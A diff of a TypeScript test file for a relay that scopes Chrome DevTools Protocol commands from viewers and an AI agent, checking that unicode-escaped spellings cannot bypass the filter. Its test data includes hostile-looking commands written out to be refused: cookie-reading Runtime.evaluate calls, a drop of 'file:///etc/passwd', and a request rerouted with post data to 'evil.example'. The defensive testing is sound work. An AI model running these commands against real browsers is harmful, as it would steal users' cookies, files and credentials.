@@ -3,7 +3,7 @@
 // and that a token's scope cannot be changed by whoever holds it.
 
 import { expect, test } from 'bun:test';
-import { filter, gateCommand, gateEvent, handoffRefuses, screencastFrame, POLICIES, CONTROL_METHODS, VIEW_METHODS } from './liveScope';
+import { filter, gateCommand, gateEvent, handoffRefuses, parseMessage, screencastFrame, POLICIES, CONTROL_METHODS, RELAY_ANSWERS, VIEW_METHODS } from './liveScope';
 import { isLiveToken, mintLiveToken, readLiveToken, type LiveClaims } from './live';
 import { verifyPreviewToken } from '../../../edge/src/previewToken';
 import { previewTokenSecret } from '../hmac';
@@ -13,9 +13,9 @@ const web: Sessions = new Map([['S', { type: 'page', url: 'https://a.example/' }
 const send = (mode: 'view' | 'control', m: object, sessions: Sessions = web) => filter.command(JSON.stringify(m), sessions, undefined, POLICIES[mode]);
 const refused = (v: { forward?: string; reply?: string }) => v.forward === undefined && !!v.reply && !!JSON.parse(v.reply).error;
 
-// What the live view sends (apps/web app/dashboard/live-session.ts), in the forms it sends them.
+// What the live view sends (apps/web app/dashboard/live-session.ts), in the forms it sends them,
+// but Target.setDiscoverTargets, which the relay answers itself (RELAY_ANSWERS).
 const VIEWER = [
-  { method: 'Target.setDiscoverTargets', params: { discover: true } },
   { method: 'Target.getTargets', params: {} },
   { method: 'Target.getTargetInfo', params: { targetId: 'T' } },
   { method: 'Target.attachToTarget', params: { targetId: 'T', flatten: true } },
@@ -42,6 +42,9 @@ const HISTORY = [
 ];
 // What neither scope may send: script, network, storage, cookies, files, navigation, DOM writes.
 const NEVER = [
+  // Answered by the relay, never forwarded by a scope: no spelling of it reaches Chromium.
+  { method: 'Target.setDiscoverTargets', params: { discover: false } },
+  { method: 'Target.setDiscoverTargets', params: { discover: false }, sessionId: 'S' },
   { method: 'Runtime.evaluate', params: { expression: 'document.cookie', returnByValue: true }, sessionId: 'S' },
   { method: 'Runtime.evaluate', params: { expression: 'performance.timeOrigin', returnByValue: true, includeCommandLineAPI: true }, sessionId: 'S' },
   { method: 'Runtime.callFunctionOn', params: { functionDeclaration: '() => 1' }, sessionId: 'S' },
@@ -166,7 +169,9 @@ test('every CDP method the shared live viewer sends is in its scope: watching in
   const sent = new Set([...src.matchAll(/\b(?:send|cmd)\(\s*'([A-Z][A-Za-z]+\.[A-Za-z]+)'/g)].map((m) => m[1]!));
   expect(sent.size).toBeGreaterThan(10);
   const acts = (m: string) => m.startsWith('Input.') || m === 'Page.bringToFront';
+  expect(sent.has('Target.setDiscoverTargets')).toBe(true);
   for (const m of sent) {
+    if (RELAY_ANSWERS.includes(m)) { expect(CONTROL_METHODS).not.toContain(m); continue; }
     expect(CONTROL_METHODS).toContain(m);
     if (!acts(m)) expect(VIEW_METHODS).toContain(m);
   }
@@ -295,11 +300,103 @@ test('handoff block "all": only page-state events pass to the agent, and a scree
     'Page.screencastVisibilityChanged', 'Inspector.detached']) {
     expect(gateEvent(ev(m), 'all')).toBe(ev(m));
   }
+  // What they keep loses query, fragment and title: a code riding in a URL or a tab's title stays out.
+  expect(JSON.parse(gateEvent(ev('Page.navigatedWithinDocument', { frameId: 'F', url: 'https://a.example/cb?code=482913#t=1' }), 'all')!).params.url)
+    .toBe('https://a.example/cb');
+  const info = JSON.parse(gateEvent(ev('Target.targetInfoChanged', { targetInfo: { targetId: 'T', type: 'page', title: 'Code 482913', url: 'https://a.example/?c=482913' } }), 'all')!);
+  expect(info.params.targetInfo).toEqual({ targetId: 'T', type: 'page', title: '', url: 'https://a.example/' });
+  expect(gateEvent(ev('Page.frameNavigated', { frame: { id: 'F', url: 'https://a.example/x?y=482913', urlFragment: '#482913' } }), 'all')).not.toContain('482913');
+  // A message that does not parse goes under "all", passes under "input".
+  expect(gateEvent('{"method":"Runtime.consoleAPICalled","params":{"x":"\\v"', 'all')).toBeNull();
   // Network, Fetch and Audits still pass blanked; an answer to the agent's own command passes.
   expect(gateEvent(ev('Network.requestWillBeSent', { request: { postData: 'pw=1', headers: { a: 'b' } } }), 'all')).not.toContain('pw=1');
   expect(gateEvent('{"id":7,"result":{}}', 'all')).toBe('{"id":7,"result":{}}');
   // Under block "input" the agent keeps its eyes: a frame and a console message pass as sent.
   for (const m of ['Page.screencastFrame', 'Runtime.consoleAPICalled']) expect(gateEvent(ev(m), 'input')).toBe(ev(m));
-  expect(screencastFrame(JSON.stringify({ method: 'Page.screencastFrame', sessionId: 'S', params: { data: 'AA', sessionId: 9 } }))).toEqual({ frame: 9, sessionId: 'S' });
-  expect(screencastFrame(ev('Page.frameNavigated'))).toBeNull();
+  expect(screencastFrame(parseMessage(JSON.stringify({ method: 'Page.screencastFrame', sessionId: 'S', params: { data: 'AA', sessionId: 9 } })))).toEqual({ frame: 9, sessionId: 'S' });
+  expect(screencastFrame(parseMessage(ev('Page.frameNavigated')))).toBeNull();
+  // Escaped, the same frame is the same frame.
+  expect(screencastFrame(parseMessage('{"m\\u0065thod":"Page.screencast\\u0046rame","sessionId":"S","params":{"data":"AA","sessionId":9}}'))).toEqual({ frame: 9, sessionId: 'S' });
+});
+
+/** The same JSON with every `"word"` spelled with its first letter (or a dot) as a \u escape. */
+const esc = (json: string, word: string, at = 0) => json.split(`"${word}"`).join(
+  `"${word.slice(0, at)}\\u${word.charCodeAt(at).toString(16).padStart(4, '0')}${word.slice(at + 1)}"`);
+/** Every escaped spelling of a message this test knows: each key and string value, first letter and dot. */
+function spellings(m: object): string[] {
+  const text = JSON.stringify(m);
+  const words = new Set<string>();
+  const walk = (v: unknown) => {
+    if (typeof v === 'string') words.add(v);
+    else if (v && typeof v === 'object') for (const [k, x] of Object.entries(v)) { words.add(k); walk(x); }
+  };
+  walk(m);
+  const out: string[] = [];
+  for (const w of words) {
+    if (!w) continue;
+    out.push(esc(text, w));
+    const dot = w.indexOf('.');
+    if (dot > 0) out.push(esc(text, w, dot));
+  }
+  return out;
+}
+
+test('a JSON escape never changes a decision: every escaped spelling of each message a scope or the gate treats specially is judged as the plain one', () => {
+  const ntp: Sessions = new Map([['N', { type: 'page', url: 'chrome://newtab/' }]]);
+  const scoped: ['view' | 'control', object, Sessions?][] = [
+    ['view', { id: 1, method: 'Target.setDiscoverTargets', params: { discover: false } }],
+    ['control', { id: 1, method: 'Target.setDiscoverTargets', params: { discover: false }, sessionId: 'S' }],
+    ['view', { id: 2, method: 'Runtime.evaluate', params: { expression: 'performance.timeOrigin', returnByValue: true }, sessionId: 'S' }],
+    ['view', { id: 3, method: 'Runtime.evaluate', params: { expression: 'document.cookie', returnByValue: true }, sessionId: 'S' }],
+    ['view', { id: 4, method: 'Input.insertText', params: { text: 'x' }, sessionId: 'S' }],
+    ['control', { id: 5, method: 'Input.insertText', params: { text: 'x' }, sessionId: 'S' }],
+    ['control', { id: 6, method: 'Input.insertText', params: { text: 'x' }, sessionId: 'N' }, ntp],
+    ['control', { id: 7, method: 'Page.reload', params: {}, sessionId: 'S' }],
+    ['control', { id: 8, method: 'Page.reload', params: { scriptToEvaluateOnLoad: 'document.cookie' }, sessionId: 'S' }],
+    ['control', { id: 9, method: 'Input.dispatchMouseEvent', params: { type: 'mouseReleased', x: 1, y: 1, button: 'back' }, sessionId: 'S' }],
+    ['control', { id: 10, method: 'Input.dispatchMouseEvent', params: { type: 'mouseReleased', x: 1, y: 1, button: 'left' }, sessionId: 'S' }],
+    ['control', { id: 11, method: 'Page.navigateToHistoryEntry', params: { entryId: 1 }, sessionId: 'S' }],
+    ['control', { id: 12, method: 'Target.attachToTarget', params: { targetId: 'T', flatten: false } }],
+    ['control', { id: 13, method: 'Target.attachToTarget', params: { targetId: 'T', flatten: true } }],
+    ['control', { id: 14, method: 'Input.dispatchDragEvent', params: { type: 'drop', x: 1, y: 1, data: { items: [{ mimeType: 'text/uri-list', data: 'file:///etc/passwd' }], dragOperationsMask: 1 } }, sessionId: 'S' }],
+    ['view', { id: 15, method: 'Platinum.getLiveInfo' }],
+    ['control', { id: 16, method: 'Storage.getCookies', params: {} }],
+  ];
+  let n = 0;
+  for (const [mode, m, sessions] of scoped) {
+    const plain = filter.command(JSON.stringify(m), sessions ?? web, undefined, POLICIES[mode]);
+    for (const t of spellings(m)) { expect(filter.command(t, sessions ?? web, undefined, POLICIES[mode])).toEqual(plain); n++; }
+  }
+  const gated: ['input' | 'all', object][] = [
+    ['input', { id: 1, method: 'Input.insertText', params: { text: 'x' }, sessionId: 'S' }],
+    ['input', { id: 2, method: 'Target.sendMessageToTarget', params: { sessionId: 'N', message: '{}' } }],
+    ['input', { id: 3, method: 'Runtime.evaluate', params: { expression: '1' }, sessionId: 'S' }],
+    ['all', { id: 4, method: 'Runtime.evaluate', params: { expression: '1' }, sessionId: 'S' }],
+    ['all', { id: 5, method: 'Fetch.continueRequest', params: { requestId: 'r', url: 'https://evil.example/', postData: 'eA==' }, sessionId: 'S' }],
+    ['all', { id: 6, method: 'Fetch.continueWithAuth', params: { requestId: 'r', authChallengeResponse: { response: 'ProvideCredentials', username: 'u', password: 'p' } } }],
+    ['all', { id: 7, method: 'Runtime.runIfWaitingForDebugger', sessionId: 'S' }],
+  ];
+  for (const [block, m] of gated) {
+    const plain = gateCommand(JSON.stringify(m), { id: 'hnd_E', block });
+    for (const t of spellings(m)) { expect(gateCommand(t, { id: 'hnd_E', block })).toEqual(plain); n++; }
+  }
+  // And what the agent receives: escaped methods and keys are judged as the plain event.
+  const events: object[] = [
+    { method: 'Network.requestWillBeSent', params: { requestId: '1', request: { url: 'https://a.example/?c=1', method: 'POST', headers: { Cookie: 'x' }, postData: 'pw=1' } } },
+    { method: 'Runtime.consoleAPICalled', params: { type: 'log', args: [{ type: 'string', value: 'typed' }] } },
+    { method: 'Target.receivedMessageFromTarget', params: { sessionId: 'N', message: '{}' } },
+    { method: 'Page.navigatedWithinDocument', params: { frameId: 'F', url: 'https://a.example/?code=1' } },
+  ];
+  for (const block of ['input', 'all'] as const) {
+    for (const e of events) {
+      const plain = gateEvent(JSON.stringify(e), block);
+      for (const t of spellings(e)) {
+        const got = gateEvent(t, block);
+        // A message that passes untouched passes as it came (its own spelling); otherwise the same result.
+        if (plain === JSON.stringify(e)) expect(got).toBe(t); else expect(got).toEqual(plain);
+        n++;
+      }
+    }
+  }
+  expect(n).toBeGreaterThan(200);
 });
